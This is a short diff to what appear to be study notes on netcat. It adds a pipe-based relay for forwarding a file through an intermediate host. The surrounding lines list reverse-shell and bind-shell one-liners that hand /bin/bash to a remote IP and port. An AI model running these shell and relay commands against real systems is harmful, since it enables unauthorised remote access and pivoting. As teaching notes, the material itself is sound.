@@ -263,6 +263,10 @@ s.sendto(packet, (dst_ip, 0))
 > can be referenced by more than one process, has an assigned location, persistent  
 > Listener = nc -lp PORT <> file, Client = nc IP PORT <> file  
 > nc -lp PORT > PIPE | nc -lp PORT < PIPE  
+```
+ nc -lp PORT where you want file, nc -lp PORT > PIPE (nc IP PORT > PIPE) | nc IP PORT < PIPE  
+ receives from relay, listens (or connects) to original target port, connects/sends the file to the final destination
+```
 > nc -c /bin/bash IP PORT, /bin/bash | nc IP PORT  
 > nc -lp PORT -vvv
 > nc -lp PORT -e /bin/bash  
